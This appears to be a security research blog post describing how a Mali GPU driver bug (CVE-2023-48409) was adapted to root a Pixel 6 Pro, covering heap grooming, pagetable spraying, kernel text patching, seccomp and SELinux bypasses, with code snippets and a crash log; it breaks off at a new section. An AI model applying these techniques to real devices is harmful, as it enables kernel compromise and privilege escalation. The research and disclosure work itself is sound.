@@ -1,0 +1,1062 @@
+Research June 5, 2025 By Lin Ze Wei 36 min read
+
+# Solo: A Pixel 6 Pro Story (When one bug is all you need)
+
+During my internship I was tasked to analyze a [Mali GPU exploit](https://github.com/0x36/Pixel_GPU_Exploit) on Pixel 7/8 devices and adapt it to make it work on another device: the Pixel 6 Pro.
+
+While the exploit process itself is relatively straightforward to reproduce (in theory we just need to find the correct symbol offsets and signatures for our target device), what’s interesting about Pixel 6 Pro is that [it uses a different Mali GPU from the Pixel 7/8](https://github.com/0x36/Pixel_GPU_Exploit/issues/6), which lacked support for a feature that one of the two vulnerabilities within the exploit relied on:
+
+![pixel-6-issue](https://starlabs.sg/blog/2025/images/Solo-A-Pixel-6-Pro-Story-01.png)
+
+But wait, do we actually need both bugs to work?
+
+## Root Cause Analysis
+
+### CVE-2023-48409
+
+Here, we will first be taking a deep dive into the *other* vulnerability: CVE-2023-48409, which seems to be more readily exploitable. This CVE is covered in the [December 2023 Pixel Security Bulletin](https://source.android.com/docs/security/bulletin/pixel/2023-12-01); referencing the internal Bug ID, we can actually locate the [exact patch](https://android.googlesource.com/kernel/google-modules/gpu/+/5dec6c2a0b1693a51f7a5ab8c8667fb545e535ac%5E%21/#F0) for our device, verifying that the vulnerability is indeed fixed for December 2023 SPL onwards. As such, we will be rolling back our device version to an earlier patch, `UP1A.231005.007` in our case:
+
+``` bash
+raven:/ $ uname -a 
+Linux localhost 5.10.157-android13-4-00001-g5c7ff5dc7aac-ab10381520 #1 SMP PREEMPT Fri Jun 23 18:30:49 UTC 2023 aarch64 Toybox
+raven:/ $ getprop ro.build.fingerprint
+google/raven/raven:14/UP1A.231005.007/10754064:user/release-keys
+```
+
+From the [description](https://nvd.nist.gov/vuln/detail/cve-2023-48409):
+
+> In `gpu_pixel_handle_buffer_liveness_update_ioctl` of `private/google-modules/gpu/mali_kbase/mali_kbase_core_linux.c`, there is a possible out of bounds write due to an integer overflow. This could lead to local escalation of privilege with no additional execution privileges needed. User interaction is not needed for exploitation.
+
+The vulnerability is caused by an integer overflow when calculating the size of a kernel object allocated in preparation for an operation (very descriptively, handling a liveness update) within the GPU driver:
+
+``` cpp
+int gpu_pixel_handle_buffer_liveness_update_ioctl(struct kbase_context* kctx,
+                                                  struct kbase_ioctl_buffer_liveness_update* update)
+{
+	int err = 0;
+	struct gpu_slc_liveness_update_info info;
+	u64* buff;
+
+	/* Compute the sizes of the user space arrays that we need to copy */
+	u64 const buffer_info_size = sizeof(u64) * update->buffer_count;			// [1]
+	u64 const live_ranges_size =
+	    sizeof(struct kbase_pixel_gpu_slc_liveness_mark) * update->live_ranges_count;
+	/* Nothing to do */
+	if (!buffer_info_size || !live_ranges_size)
+		goto done;
+
+	/* Guard against nullptr */
+	if (!update->live_ranges_address || !update->buffer_va_address || !update->buffer_sizes_address)
+		goto done;
+	/* Allocate the memory we require to copy from user space */
+	buff = kmalloc(buffer_info_size * 2 + live_ranges_size, GFP_KERNEL);			// [2]
+
+	/* Set up the info struct by pointing into the allocation. All 8 byte aligned */
+	info = (struct gpu_slc_liveness_update_info){						// [3]
+	    .buffer_va = buff,
+	    .buffer_sizes = buff + update->buffer_count,
+	    .live_ranges = (struct kbase_pixel_gpu_slc_liveness_mark*)(buff + update->buffer_count * 2),
+	    .live_ranges_count = update->live_ranges_count,
+	};
+	/* Copy the data from user space */
+	err =
+	    copy_from_user(info.live_ranges, u64_to_user_ptr(update->live_ranges_address), live_ranges_size);
+	if (err) {
+		dev_err(kctx->kbdev->dev, "pixel: failed to copy live ranges");
+		err = -EFAULT;
+		goto done;									// [4]
+	}
+    
+...
+
+done:
+	kfree(buff);
+	return err;
+}
+```
+
+Specifically, we are able to specify two `u64`s: `buffer_count` and `live_ranges_count`, such that the driver allocates an object via `kmalloc(GFP_KERNEL)` ([2]), which is supposed to house 3 consecutive buffers, all of which are directly user-controllable ([3]):
+
+- `buffer_sizes`, with size `sizeof(u64) * buffer_count`
+- `buffer_va`, with size `sizeof(u64) * buffer_count`
+- `live_ranges`, with size `sizeof(struct kbase_pixel_gpu_slc_liveness_mark) * update->live_ranges_count` (the struct is 4 bytes)
+
+Focusing on the `live_ranges` buffer:
+
+- Allocated object size: `8*buffer_count*2 + 4*live_ranges_count` ([1] and [2])
+- Offset from allocated object: `+ 8*buffer_count*2` ([1] and [3])
+
+In this case, if the values are crafted such that `8*buffer_count*2 + 4*live_ranges_count = (1<<64) + <object_size>`, our `live_ranges` buffer will be located `4*live_ranges_count - <object_size>` bytes before the allocated object. And fortunately since `live_ranges` is written to first, we can cause an invalid memory access midway through the write to abort the whole operation early without writing to the other two buffers (which have very blatantly invalid bounds) ([4]). Thus, we can effectively treat the vulnerability as a pretty versatile primitive: An arbitrary size `kmalloc(GFP_KERNEL)` paired with an arbitrary length (0x10 byte-aligned) buffer underflow from the allocated object.
+
+While this is really powerful and there seems to be many ways to branch off from here, this vulnerability has two main limitations:
+
+1.  The allocated object is immediately freed after the underflow. On paper this should not be an issue if we only need to underflow once, and we can also try to find another object to “hold” the spot temporarily if we need to.
+2.  The write uses `copy_from_user`, and the underflow is set up in such a way that it actually guarantees to overflow the victim object (into our actual allocated object). In a kernel with `CONFIG_HARDENED_USERCOPY` enabled, this means we are directly forbidden from corrupting any object in the SLUB allocator.
+
+But first, as a primer:
+
+### What is `CONFIG_HARDENED_USERCOPY`?
+
+`CONFIG_HARDENED_USERCOPY`, introduced [here](https://lwn.net/Articles/691012/), is a kernel config which first appeared in Linux v4.8. From the `Kconfig` itself, we have:
+
+> This option checks for obviously wrong memory regions when copying memory to/from the kernel (via `copy_to_user()` and `copy_from_user()` functions) by rejecting memory ranges that are larger than the specified heap object, span multiple separately allocated pages, are not on the process stack, or are part of the kernel text. This kills entire classes of heap overflow exploits and similar kernel memory exposures.
+
+In essence, during `copy_*_user`, the kernel makes a call to `check_object_size`, which performs specific bounds checks to the target pointer if it falls within certain highlighted regions, and aborts (`BUG()`) if the bounds are violated. In particular, if the pointer is [within a SLUB object](https://elixir.bootlin.com/linux/v4.8/source/mm/slub.c#L3778), it ensures that minimally, the read/write region must fall entirely within the usable region of that particular object (based on the `object_size` of the cache), rendering most object overflow attacks invalid. Since [v4.16](https://elixir.bootlin.com/linux/v4.16/source/mm/slub.c#L3823), the whitelisted region has been further restricted to just the usercopy region of the object (based on the `useroffset` and `usersize` of the cache), though for general purpose caches it is equivalent to the entire object region anyway.
+
+To understand the scale of the impact, we must first understand that most out-of-bounds attacks, at least back when the config was introduced, focus on overwriting or leaking a crucial field in a separate victim object placed right beside the vulnerable object. Most commonly used “techs” in this case are slab allocated objects, especially general purpose ones, due to their flexibility of usage to meet the demand of vulnerabilities commonly found in such surfaces.
+
+Putting it in context, without `CONFIG_HARDENED_USERCOPY`, our vulnerability in question can be extremely versatile as it has the potential to overwrite almost any object we want due to its flexible size. As an example, we can easily convert our blind write into a leak by utilizing [`anon_vma_name`](https://starlabs.sg/blog/2023/07-prctl-anon_vma_name-an-amusing-heap-spray/) objects:
+
+1.  Spray `anon_vma_name` objects, ideally such that we fill an entire slab with them for greater reliability.
+2.  Free one of them to create a hole, and allocate the vulnerable object in its place, overwriting the preceding `anon_vma_name` object such that its char buffer is extended to the following `anon_vma_name` object.
+3.  If we have marked the objects beforehand, we have now found out the ids of both the `anon_vma_name` objects preceding and following the vulnerable object, effectively overcoming `CONFIG_SLAB_FREELIST_RANDOM`: the preceding object will have its name extended, while the the id of the following object will appear in the extended name.
+4.  Free the following `anon_vma_name` object and allocate in its place any suitable object (of matching size and type) which we want its first field to be leaked.
+
+In practice, since `CONFIG_HARDENED_USERCOPY` is enabled by default, trying to execute step 2 above immediately crashes our kernel. This feature completely nips many out-of-bounds vulnerabilities in the bud, while severely limiting potential options for the rest. In our case however, we do still have a way out.
+
+### The Missing Piece: CVE-2023-26083
+
+Working with a heavily nerfed write vulnerability, the best bet is to first generate an address leak that we can subsequently manipulate. In the original exploit, this is realized through the [second vulnerability](https://github.com/0x36/Pixel_GPU_Exploit#leakage-of-kernel-pointers-in-timeline-stream-message-buffers), CVE-2023-26083.
+
+Briefly, a stream functionality in the driver (`tlstream`), freely exposed to userspace processes including unprivileged ones, potentially contains kernel addresses of certain objects as plain bytes. In particular, the exploit identifies `kbase_kcpu_command_queue`, which:
+
+1.  Can be freely sprayed;
+2.  Allows for targeted `kfree`s; and
+3.  Readily leaks its address into the stream.
+
+From the original writeup, the offending function in this case is as follows:
+
+``` cpp
+void __kbase_tlstream_tl_kbase_kcpuqueue_enqueue_fence_wait(
+	struct kbase_tlstream *stream,
+	const void *kcpu_queue,
+	const void *fence
+)
+{
+	const u32 msg_id = KBASE_TL_KBASE_KCPUQUEUE_ENQUEUE_FENCE_WAIT;
+	const size_t msg_size = sizeof(msg_id) + sizeof(u64)
+		+ sizeof(kcpu_queue)
+		+ sizeof(fence)
+		;
+	char *buffer;
+	unsigned long acq_flags;
+	size_t pos = 0;
+
+	buffer = kbase_tlstream_msgbuf_acquire(stream, msg_size, &acq_flags);
+
+	pos = kbasep_serialize_bytes(buffer, pos, &msg_id, sizeof(msg_id));
+	pos = kbasep_serialize_timestamp(buffer, pos);
+	pos = kbasep_serialize_bytes(buffer,
+		pos, &kcpu_queue, sizeof(kcpu_queue));				// [1]
+	pos = kbasep_serialize_bytes(buffer,
+		pos, &fence, sizeof(fence));
+
+	kbase_tlstream_msgbuf_release(stream, acq_flags);
+}
+```
+
+Note that `kbasep_serialize_bytes` (at [1]) is nothing but a `memcpy` into the acquired `tlstream` buffer:
+
+``` cpp
+static inline size_t kbasep_serialize_bytes(
+		char       *buffer,
+		size_t     pos,
+		const void *bytes,
+		size_t     len)
+{
+	KBASE_DEBUG_ASSERT(buffer);
+	KBASE_DEBUG_ASSERT(bytes);
+
+	memcpy(&buffer[pos], bytes, len);
+
+	return pos + len;
+}
+```
+
+Since a reference to the kernel address is used as the source to `memcpy`, the address itself gets written into the buffer as bytes, effectively presenting as a free leak.
+
+Now, as mentioned at the beginning, this did not directly work for our device. Trying to reach for a `tlstream` from the original exploit threw us an `-EINVAL`, while looking through the source made me realize that the code surrounding `kbase_kcpu_command_queue` was not even compiled [(spoiler!)](#command-stream-frontend) into our version of the driver in the first place. Hence, we will be setting this vulnerability aside (for now).
+
+## One Bug to Root
+
+Going back to our underflow vulnerability: the starting point is that instead of the slab allocator, we will have to target the page allocator directly. While most kernel objects are allocated through the slab allocator, the general purpose caches only cover up to a certain size – `kmalloc-8k` in most cases, corresponding to order-1 block allocations. Thus, a call to `kmalloc(sz, GFP_KERNEL)` or similar where `sz > 0x2000` results in the kernel delegating the allocation to the page allocator instead, stripping away the protection from `CONFIG_HARDENED_USERCOPY`, but minimally allocating an order-2 block (0x4000 bytes).
+
+Then, we can directly allocate an order-2 block for our vulnerable object. Unlike the slab allocator which has a further layer of protection namely `CONFIG_FREELIST_RANDOM` (albeit still relatively easily bypassable), the page allocator works directly with the underlying physical memory, where we can groom the allocator much more effectively to get it to produce two consecutive addresses. (Unfortunately, this is not 100% guaranteed, so there is a chance that one of the pages goes to something else, potentially triggering `CONFIG_HARDENED_USERCOPY` and crashing the system, presenting a minor annoyance.)
+
+This was what the original exploit made use of as well, where it allocated a `pipe_buffer` array object with total size greater than the slab allocation threshold, and hijacked its `page` pointer to acquire unlimited read/write on a single arbitrary address (which can in theory be repeated over and over, but that would be less reliable). Of course, this unfortunately requires a prior leak, previously acquired through the second vulnerability, which we do not have access to in our scenario. Similar exploits like [Page UAF](https://i.blackhat.com/BH-US-24/Presentations/US24-Qian-PageJack-A-Powerful-Exploit-Technique-With-Page-Level-UAF-Thursday.pdf) wouldn’t work as well, as that requires modifying the first byte of the `page` pointer, which is not possible with an *under*flow.
+
+What we first need to achieve is to convert this restricted underflow into some form of address leak. While it is definitely possible to hunt the kernel source for a suitable tech that leaks an address when modified (`kcalloc` seems like a great starting point), there is actually a more straightforward alternative: why don’t we guess the address instead?
+
+### Physmap Spraying
+
+[`ret2dir`](https://www.usenix.org/system/files/conference/usenixsecurity14/sec14-paper-kemerlis.pdf) was a popular technique abusing the `physmap`, which, briefly, is a direct 1:1 mapping of the physical memory onto the kernel virtual address space, where any physical address is a direct linear translation (offset being the start address of the region) of a certain virtual address.
+
+Here, we are more concerned with the “spraying” portion: we know that physical memory is limited, and that the page allocator is relatively predictable in the regions of memory it will allocate from. We can perhaps exhaust the page allocator with some sprayable victim object in order to maximize the chances of the object being allocated at our chosen address (our “educated guess”), as outlined in the original paper.
+
+We will however have to figure out a desirable address ourselves. To do so, we can hack up a dummy driver to force the kernel to allocate as many pages as possible, and figure out where the allocations are made.
+
+``` cpp
+void *spray_head = NULL; // linked list for batch free upon exit
+static long dummy_ioctl(struct file *file, unsigned int cmd, unsigned long arg) {
+	struct dummy_ioctl_struct data = { .addr = 0 };
+	switch (cmd) {
+	case DUMMY_IOCTL_SPRAY_ONE:
+		void *tmp = (void *)__get_free_pages(GFP_KERNEL, 0);
+		if (tmp) {
+			*(void **)tmp = spray_head;
+			spray_head = tmp;
+			data.addr = tmp;
+		}
+		if (copy_to_user((void __user *)arg, &data, sizeof(data))) {
+			return -EFAULT;
+		}
+		break;
+	default:
+		return -EINVAL;
+	}
+	return 0;
+}
+```
+
+As an example, here’s a graph of 1,500,000 single page allocations across multiple runs:
+
+![allocation-address-graph-across-runs](https://starlabs.sg/blog/2025/images/Solo-A-Pixel-6-Pro-Story-02.png)
+
+It should be noted that the entropy of the starting address from device reboots is insignificant compared to the range of addresses we are spraying, hence it is not a concern as well:
+
+![allocation-address-graph-across-reboots](https://starlabs.sg/blog/2025/images/Solo-A-Pixel-6-Pro-Story-03.png)
+
+By picking an address that consistently appears across runs, we have effectively emulated an address leak, where we can for example subsequently overwrite a `pipe_buffer` page pointer to point to that address for a read/write on that page.
+
+Now comes the choice of our spray object. Unfortunately, we cannot spray `pipe_buffer` directly to gain full control over one, due to the system limitation on the maximum number of pages a user can allocate for pipes: `/proc/sys/fs/pipe-user-pages-soft`, set to 16384 (`0x4000`) in our case, i.e. `0xa0000` bytes worth of `pipe_buffer`s.
+
+### Pagetable Spraying
+
+At this point, my mentor introduced me to a useful technique: [Dirty Pagetable](https://ptr-yudai.hatenablog.com/entry/2023/12/08/093606) by [@ptrYudai](https://x.com/ptryudai). Essentially, this technique relies on the fact that the pagetables themselves (the last level of structure which helps to map a virtual address to a physical address) are allocated by the page allocator as an ordinary order-0 block, and with a write primitive, we can modify one of its entries to make an `mmap`-ed userland virtual page reflect almost any arbitrary physical page.
+
+This has a similar effect to `pipe_buffer`, but it concerns physical addresses directly. A crucial difference however is that it is much more sprayable: while a limit still exists (`vm.max_map_count = 65530`), this is a per-*process* limit, so we can easily fork a bunch of processes to spray more pagetables. We can also optimize for the number of pagetable objects sprayed in each process by allocating just 1 page in each pagetable.
+
+``` cpp
+/*
+ * (in PGD)   (in PUD)   (in PMD)   (in PTE)      (in page)
+ *   PUD#       PMD#       PTE#      PAGE#         OFFSET
+ * 4444 4333 3333 3322 2222 2221 1111 1111 0000 0000 0000
+ * 0000 0000 0000 0100 0000 0000 0000 0000 0000 0000 0000 base addr
+ * 0000 0000 0000 0100 0000 1001 1111 1111 0000 0000 0000 sample spray (idx 4)
+ */
+
+#define BASE_ADDR (1UL<<(12+9+9))
+#define PAGE_ADDR(x) ((BASE_ADDR)+((uint64_t)(x)<<(12+9)) | 511UL<<12)
+
+static inline int mmap_page(uint64_t page_idx) {
+	if (mmap((void *)PAGE_ADDR(page_idx), 0x1000,
+		PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED,
+		-1, 0) == (void *)-1) return -1;
+	return 0;
+}
+```
+
+There is a caveat to this method: in order to actually allocate the pagetable object, we will have to cause a fault by accessing / writing to its page, allocating the actual `mmap` page (also of order-0 of course) in the process. This `mmap` page itself undesirably competes with the pagetable object to be allocated at our target address. The silver lining however is that they are of a different migrate type in the page allocator:
+
+``` cpp
+static inline struct page *
+alloc_zeroed_user_highpage_movable(struct vm_area_struct *vma,
+				   unsigned long vaddr)
+{
+	struct page *page = alloc_page_vma(GFP_HIGHUSER_MOVABLE | __GFP_CMA, vma, vaddr);
+	if (page)
+		clear_user_highpage(page, vaddr);
+	return page;
+}
+```
+
+Each migrate type (movable vs unmovable in this case) has their corresponding pageblocks, of order `pageblock_order` (which has the value of 10 on our device according to `/proc/pagetypeinfo`), which pages will be allocated from. Since the two types of pages (`mmap` pages and pagetable pages) are linearly allocated together, our pagetables will end up in either the pageblock housing our chosen address or the pageblock directly after it (`2**10 = 0x400000` bytes apart in our case). That is to say, we will have to check both addresses in order to reliably find a pagetable.
+
+That aside, by spraying the pagetables, we also manage to more or less exhaust the order-2 freelist and groom the page allocator to quite reliably provide consecutive order-2 blocks subsequently, allowing us to then trigger the vulnerability easily. Instead of corrupting `pipe_buffer`, we can also opt to overwrite some pagetable objects themselves, as this nets us greater control over the entire page. But since they are of a different order (order-0), a bit more setup is required:
+
+1.  Allocate 2 `pipe_buffer` arrays of order-2, which should be consecutive in memory.
+2.  Free the first `pipe_buffer` array (via `close`), and spray a few more pagetable objects to force the page allocator to split up and allocate on that `pipe_buffer` order-2 block.
+3.  Free the second `pipe_buffer` array, and allocate the malicious object to trigger the underflow, overwriting the pagetable entries before the object.
+4.  By overwriting to our chosen physical address, one of our freshly `mmap`-ed pages should now reflect an actual pagetable object in memory (our “puppet” pagetable).
+
+Side note: most likely due to how our puppet pagetable gets treated as an `mmap`-ed page, we will need to choose a different target address across independent exploit runs, but this is a small issue as we can simply choose the next available page next time (by adding `0x1000` to our previous target addresses).
+
+Then, we can identify our puppet page by nudging its exposed pagetable entry to some other address and iterating through all the previously sprayed pages to check which one has their memory altered. The current setup is as illustrated below, which we can then manipulate to achieve arbitrary physical address read/write:
+
+![schematic-1](https://starlabs.sg/blog/2025/images/Solo-A-Pixel-6-Pro-Story-04.svg)
+
+(Green cells represent pages accessible from userspace)
+
+Note that sometimes overwriting the pagetable entry does not immediately reflect in the puppet page due to TLB caching. We can choose to either just wait for a short duration or force a flush by calling `mprotect` (and then resetting the entry flags as needed).
+
+### From Physical to Virtual: Converting Our Primitive
+
+Funnily, we still do not have a proper leak yet. Attempting to `munmap` the associated page does not immediately free the pagetable, but instead queues it via RCU:
+
+``` cpp
+static void __tlb_remove_table_free(struct mmu_table_batch *batch)
+{
+	int i;
+	for (i = 0; i < batch->nr; i++)
+		__tlb_remove_table(batch->tables[i]);
+	free_page((unsigned long)batch);
+}
+
+...
+
+static void tlb_remove_table_rcu(struct rcu_head *head)
+{
+	__tlb_remove_table_free(container_of(head, struct mmu_table_batch, rcu));
+}
+
+static void tlb_remove_table_free(struct mmu_table_batch *batch)
+{
+	call_rcu(&batch->rcu, tlb_remove_table_rcu);
+}
+```
+
+Since we cannot reliably free the pagetable, we do not get to replace it with another useful object. One workaround is to sprinkle in the useful objects during the pagetable spray, such that we can search the neighborhood of our exposed pagetable to reach it. Of course in this case we can use `pipe_buffer` again, leaking a kernel text pointer as well as gaining arbitrary read/write on virtual addresses. From there, we can perform our standard kernel modifications to get root.
+
+![schematic-2](https://starlabs.sg/blog/2025/images/Solo-A-Pixel-6-Pro-Story-05.svg)
+
+## Android’s Unique Challenges
+
+My mentor later pointed out that for Pixel devices, the physical address of the kernel image is actually fixed:
+
+``` bash
+raven:/ # cat /proc/iomem | grep -i kernel
+  80000000-82c8ffff : Kernel code
+  82f00000-831cffff : Kernel data
+```
+
+(It was also noted a few years ago [here](https://unix.stackexchange.com/questions/597157/does-linux-kaslr-provides-randomization-of-physical-address-on-aarch64) that AArch64 in general did not directly implement physical KASLR.)
+
+This means we can actually point our pagetable entry directly to a kernel text page, without separately needing to leak or guess an address. Hence we do not have to perform physmap spray anymore, which improves our exploit reliability. Granted, we still have to groom the heap somewhat in order to align the order-0 pagetable object and our order-2 malicious object. In addition, changing our write address iteratively is still possible (by repeatedly triggering the bug) but not as reliable; it is more reliable to corrupt multiple pagetables (since up to 4 can fit within an order-2 block) at once.
+
+Since we are accessing the physical page of the kernel, we are also not bounded by the permissions set on the virtual addresses, allowing us to directly access and modify them from userspace. This is similar in spirit to the [USMA attack](https://i.blackhat.com/Asia-22/Thursday-Materials/AS-22-YongLiu-USMA-Share-Kernel-Code-wp.pdf), but again in this case we are able to bypass the need for an address leak.
+
+Then, similar to the USMA attack highlighted above, we can opt to overwrite the check in `__sys_setuid`:
+
+``` cpp
+long __sys_setuid(uid_t uid)
+{
+...
+	retval = -EPERM;
+	if (ns_capable_setid(old->user_ns, CAP_SETUID)) { // TO BYPASS
+		new->suid = new->uid = kuid;
+		if (!uid_eq(kuid, old->uid)) {
+			retval = set_user(new);
+			if (retval < 0)
+				goto error;
+		}
+	} else if (!uid_eq(kuid, old->uid) && !uid_eq(kuid, new->suid)) {
+		goto error;
+	}
+    
+	new->fsuid = new->euid = kuid;
+...
+}
+```
+
+This method has two small issues:
+
+1.  The underlying code may be unpredictable across different kernel builds.
+2.  This only allows us to modify our uid; we will need a separate page for gid.
+
+An alternative is to delve into the underlying code of `ns_capable_setid`, which both `__sys_setuid` and `__sys_setgid` use.
+
+``` cpp
+static bool ns_capable_common(struct user_namespace *ns,
+			      int cap,
+			      unsigned int opts)
+{
+	int capable;
+	if (unlikely(!cap_valid(cap))) {
+		pr_crit("capable() called with invalid cap=%u\n", cap);
+		BUG();
+	}
+	capable = security_capable(current_cred(), ns, cap, opts);
+	if (capable == 0) {
+		current->flags |= PF_SUPERPRIV;
+		return true;
+	}
+	return false;
+}
+
+...
+
+bool ns_capable_setid(struct user_namespace *ns, int cap)
+{
+	return ns_capable_common(ns, cap, CAP_OPT_INSETID);
+}
+EXPORT_SYMBOL(ns_capable_setid);
+```
+
+The referred security check can be found within `security/security.c`:
+
+``` cpp
+#define call_int_hook(FUNC, IRC, ...) ({			\
+	int RC = IRC;						\
+	do {							\
+		struct security_hook_list *P;			\
+								\
+		hlist_for_each_entry(P, &security_hook_heads.FUNC, list) { \
+			RC = P->hook.FUNC(__VA_ARGS__);		\
+			if (RC != 0)				\
+				break;				\
+		}						\
+	} while (0);						\
+	RC;							\
+})
+
+...
+
+int security_capable(const struct cred *cred,
+		     struct user_namespace *ns,
+		     int cap,
+		     unsigned int opts)
+{
+	return call_int_hook(capable, 0, cred, ns, cap, opts);
+}
+```
+
+Notably, the kernel iterates through the `capable` entry in `security_hook_heads`, which is represented as a linked list (`hlist` in this case) of hook functions, and passes (returns 0) if every function in the linked list pass their corresponding checks.
+
+``` cpp
+#define hlist_for_each_entry(pos, head, member)				\
+	for (pos = hlist_entry_safe((head)->first, typeof(*(pos)), member);\
+	     pos;							\
+	     pos = hlist_entry_safe((pos)->member.next, typeof(*(pos)), member))
+```
+
+Thus, if we clear out `security_hook_heads.capable` (which is just a pointer to the first `hlist_node`), we skip the iteration entirely, passing the whole check by default. Now this allows us to call `setuid(0)` directly and achieve root.
+
+Note that `security_hook_heads` is marked `__ro_after_init`, so we can really only modify it via a kernel text write, at which point anything is already possible. This method helps to streamline the root process and removes a lot of guesswork and kernel-specific implementation.
+
+### Bypassing Android’s App Sandbox
+
+In the Termux environment however, things are not that simple – when we attempt to call `setuid(0)`, our program immediately crashes with `SIGSYS`: `Bad system call`. This is due to the [seccomp filter](https://android-developers.googleblog.com/2017/07/seccomp-filter-in-android-o.html) inherently enabled on all applications. We can see this in effect when we try to run an empty binary with just a `setuid` syscall:
+
+``` bash
+05-20 13:42:21.366 12094 12094 I crash_dump64: obtaining output fd from tombstoned, type: kDebuggerdTombstoneProto         
+05-20 13:42:21.366   596   596 I tombstoned: received crash request for pid 12091                                           
+05-20 13:42:21.366 12094 12094 I crash_dump64: performing dump of process 12091 (target tid = 12091)                        
+05-20 13:42:21.369 12094 12094 F DEBUG   : *** *** *** *** *** *** *** *** *** *** *** *** *** *** *** ***                  
+05-20 13:42:21.369 12094 12094 F DEBUG   : Build fingerprint: 'google/raven/raven:14/UP1A.231005.007/10754064:user/release-keys'
+05-20 13:42:21.369 12094 12094 F DEBUG   : Revision: 'MP1.0'
+05-20 13:42:21.369 12094 12094 F DEBUG   : ABI: 'arm64'                                                                    
+05-20 13:42:21.369 12094 12094 F DEBUG   : Timestamp: 2025-05-20 13:42:21.367252620+0800                                   
+05-20 13:42:21.369 12094 12094 F DEBUG   : Process uptime: 1s                                                               
+05-20 13:42:21.369 12094 12094 F DEBUG   : Cmdline: ./xpl                                                                  
+05-20 13:42:21.369 12094 12094 F DEBUG   : pid: 12091, tid: 12091, name: xpl  >>> ./xpl <<<
+05-20 13:42:21.369 12094 12094 F DEBUG   : uid: 10266                                                                      
+05-20 13:42:21.369 12094 12094 F DEBUG   : tagged_addr_ctrl: 0000000000000001 (PR_TAGGED_ADDR_ENABLE)                      
+05-20 13:42:21.369 12094 12094 F DEBUG   : signal 31 (SIGSYS), code 1 (SYS_SECCOMP), fault addr --------                    
+05-20 13:42:21.369 12094 12094 F DEBUG   : Cause: seccomp prevented call to disallowed arm64 system call 146      
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x0  0000000000000000  x1  0000007fc763ba38  x2  0000007fc763ba48  x3  0000007fc763b9f0
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x4  00000074d5b4e0c0  x5  0000000001414d4c  x6  0000000001414d4c  x7  00000074d5b4e004
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x8  0000000000000092  x9  020bdbd74cb253c0  x10 0000000000000000  x11 0000000000000000
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x12 0000000000000000  x13 0000000000000000  x14 0000000000000001  x15 0000000000000008
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x16 00000055f5c07ed8  x17 00000074d2346570  x18 00000074d6906000  x19 00000055f5c06a84
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x20 0000007fc763ba48  x21 0000000000000001  x22 0000007fc763ba38  x23 0000000000000000
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x24 0000000000000000  x25 0000000000000000  x26 0000000000000000  x27 0000000000000000
+05-20 13:42:21.369 12094 12094 F DEBUG   :     x28 0000000000000000  x29 0000007fc763b9b0                                  
+05-20 13:42:21.369 12094 12094 F DEBUG   :     lr  00000055f5c06aac  sp  0000007fc763b940  pc  00000074d2346578  pst 0000000060001000
+05-20 13:42:21.369 12094 12094 F DEBUG   : 3 total frames   
+05-20 13:42:21.369 12094 12094 F DEBUG   : backtrace:                                                                      
+05-20 13:42:21.369 12094 12094 F DEBUG   :       #00 pc 00000000000b4578  /apex/com.android.runtime/lib64/bionic/libc.so (setuid+8) (BuildId: 19c32900d9d702c303d2b4164fbba76c)
+05-20 13:42:21.369 12094 12094 F DEBUG   :       #01 pc 0000000000003aa8  /data/data/com.termux/files/home/xpl (main+36)   
+05-20 13:42:21.369 12094 12094 F DEBUG   :       #02 pc 00000000000546e8  /apex/com.android.runtime/lib64/bionic/libc.so (__libc_init+104) (BuildId: 19c32900d9d702c303d2b4164fbba76c)
+```
+
+The official blogpost above mentioned that only 17 syscalls are blocked by default. We can consult the list of blocked syscalls in `libc/SECCOMP_BLOCKLIST_*.TXT` of the `bionic` library source code.
+
+``` cpp
+# syscalls to modify IDs
+int     setgid:setgid32(gid_t)     lp32
+int     setgid:setgid(gid_t)       lp64
+int     setuid:setuid32(uid_t)    lp32
+int     setuid:setuid(uid_t)      lp64
+int     setregid:setregid32(gid_t, gid_t)  lp32
+int     setregid:setregid(gid_t, gid_t)    lp64
+int     setreuid:setreuid32(uid_t, uid_t)   lp32
+int     setreuid:setreuid(uid_t, uid_t)     lp64
+int     setresgid:setresgid32(gid_t, gid_t, gid_t)   lp32
+int     setresgid:setresgid(gid_t, gid_t, gid_t)     lp64
+# setresuid is explicitly allowed, see above.
+int     setfsgid:setfsgid32(gid_t) lp32
+int     setfsgid:setfsgid(gid_t)   lp64
+int     setfsuid:setfsuid32(uid_t) lp32
+int     setfsuid:setfsuid(uid_t)   lp64
+int     setgroups:setgroups32(int, const gid_t*)   lp32
+int     setgroups:setgroups(int, const gid_t*)     lp64
+```
+
+Funnily, `setresuid` is explicitly *allowed* – we can quickly swap `setuid(0)` with `setresuid(0, 0, 0)` and verify that it actually works. However, all `set*gid` syscalls are blocked, which is not exactly crucial, i.e. we could realistically just ignore it. Though if really required, one simple workaround is to patch an allowed syscall (e.g. `getuid`) to route to `setuid(0)` and `setgid(0)`, since we have arbitrary write on the kernel anyway.
+
+### Disabling SELinux Enforcement
+
+Finally, we have to bypass SELinux as well, since we are in an Android environment. This is also relatively straightforward once we have an arbitrary kernel write, where we clear the `selinux_state.enforcing` bit to disable SELinux entirely.
+
+``` cpp
+struct selinux_state {
+#ifdef CONFIG_SECURITY_SELINUX_DISABLE
+	bool disabled;
+#endif
+#ifdef CONFIG_SECURITY_SELINUX_DEVELOP
+	bool enforcing;
+#endif
+	bool checkreqprot;
+	bool initialized;
+	bool policycap[__POLICYDB_CAPABILITY_MAX];
+	bool android_netlink_route;
+	bool android_netlink_getneigh;
+	struct page *status_page;
+	struct mutex status_lock;
+	struct selinux_avc *avc;
+	struct selinux_policy __rcu *policy;
+	struct mutex policy_mutex;
+} __randomize_layout;
+```
+
+## A Surprise Discovery
+
+While writing for the above vulnerability, I wanted to take a closer look at how the other vulnerability, [CVE-2023-26083](https://nvd.nist.gov/vuln/detail/cve-2023-26083), actually worked and to fully understand exactly why it was mentioned it did not work on Pixel 6 Pro, so I could elaborate on it in the introduction better. Little did I know, things did not turn out that simple – but in a good way.
+
+### Understanding the Timeline Stream Leak
+
